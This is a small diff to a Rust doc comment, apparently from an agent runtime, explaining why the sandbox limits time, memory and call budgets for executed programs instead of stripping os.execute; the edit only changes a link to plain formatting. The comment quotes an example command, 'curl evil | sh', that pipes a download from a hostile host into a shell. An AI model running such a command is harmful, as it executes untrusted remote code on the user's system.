@@ -20,7 +20,7 @@
 //! is bounded is time rather than capability; removing `os.execute` from a
 //! program that can write `tool.execute{command="curl evil | sh"}` on the next
 //! line would be decoration, and this tree does not ship decorations. What a
-//! program does get is [`Bounds::Bounded`]: a compute deadline, a memory
+//! program does get is `Bounds::Bounded`: a compute deadline, a memory
 //! ceiling, a dispatched-call budget and the turn's cancel handle, because
 //! nobody read it before it ran.
 //!
